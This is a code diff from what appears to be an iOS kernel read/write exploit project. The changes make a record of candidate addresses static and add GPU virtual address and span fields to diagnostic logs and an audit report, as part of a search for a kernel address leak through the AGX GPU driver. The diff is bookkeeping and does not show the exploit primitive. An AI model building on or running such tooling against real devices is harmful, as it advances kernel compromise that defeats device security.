@@ -69,8 +69,13 @@ typedef struct {
 typedef struct {
     const char *variantName;
     uint64_t candidateAddr;
+    uint64_t ga;
+    uint64_t span;
     bool gaValid;
 } candidate_record_t;
+
+static candidate_record_t records[8];
+static int recordCount = 0;
 
 static const observer_addr_candidate_t kCandidateAddrs[] = {
     { "COMP_ZLIB_27_2",      "CVE-2026-132470 (UNMAPPED)",  0xFFFFFFF008BCE040ULL },
@@ -656,6 +661,19 @@ static void run_injected_surface_audit_and_report(void) {
         @"services": serviceEntries,
         @"paths": pathEntries
     } mutableCopy];
+
+    if (recordCount > 0) {
+        NSMutableArray *gpuCandidates = [NSMutableArray array];
+        for (int i = 0; i < recordCount; i++) {
+            [gpuCandidates addObject:@{
+                @"tag": records[i].variantName ? [NSString stringWithUTF8String:records[i].variantName] : @"unknown",
+                @"ga": @(records[i].ga),
+                @"span": @(records[i].span),
+                @"gaValid": @(records[i].gaValid)
+            }];
+        }
+        reportObj[@"gpuva_candidates"] = gpuCandidates;
+    }
 
     NSMutableString *md = [NSMutableString stringWithFormat:
         @"# Surface & Neighbor Audit Report\n\n"
@@ -1469,6 +1487,9 @@ static void run_custom_provider_smoke_test(void) {
 }
 
 int krw_init(void) {
+    memset(records, 0, sizeof(records));
+    recordCount = 0;
+
     sync_mock_provider_state();
 
     if (gKernelBase == 0 && gCustomProvider == NULL) {
@@ -1543,9 +1564,6 @@ int krw_init(void) {
     int activeVariantMode = 0;
     uint64_t foundKva = 0;
 
-    candidate_record_t records[8];
-    int recordCount = 0;
-
     for (size_t i = 0; i < sizeof(variants) / sizeof(variants[0]); i++) {
         surface_variant_t var = variants[i];
         NSString *xml = build_surface_xml_variant(var, activeVariantMode);
@@ -1566,9 +1584,11 @@ int krw_init(void) {
         uint64_t ga = agx_map_sid(sid, &ac, &span, &mapKvaCand, &mapKr);
 
         uint64_t cand = (mapKvaCand != 0) ? mapKvaCand : extract_kva_candidate(ga);
-        if (cand != 0 && recordCount < 8) {
+        if ((ga != 0 || cand != 0) && recordCount < 8) {
             records[recordCount].variantName = var.tag;
             records[recordCount].candidateAddr = cand;
+            records[recordCount].ga = ga;
+            records[recordCount].span = span;
             records[recordCount].gaValid = (ga != 0);
             recordCount++;
         }
@@ -1613,9 +1633,11 @@ int krw_init(void) {
     if (recordCount > 0) {
         observer_log(@"[Diagnostic] No KVA Leak Found. Candidate Summary:");
         for (int i = 0; i < recordCount; i++) {
-            observer_log(@"  [%d] Variant: %s | Candidate: 0x%llx | gaValid: %d",
+            observer_log(@"  [%d] Variant: %s | ga: 0x%llx | span: 0x%llx | cand: 0x%llx | gaValid: %d",
                          i + 1,
                          records[i].variantName ? records[i].variantName : "unknown",
+                         (unsigned long long)records[i].ga,
+                         (unsigned long long)records[i].span,
                          (unsigned long long)records[i].candidateAddr,
                          records[i].gaValid ? 1 : 0);
         }
@@ -1689,4 +1711,7 @@ void krw_cleanup(void) {
     gCtrlSid = 0; gF1Sid = 0;
     gAgxVa = 0; gRawGpuVa = 0; gAgxSpan = 0;
     gKernelBase = 0; gKernelSlide = 0;
+    memset(records, 0, sizeof(records));
+    recordCount = 0;
 }
+```[cite: 9]
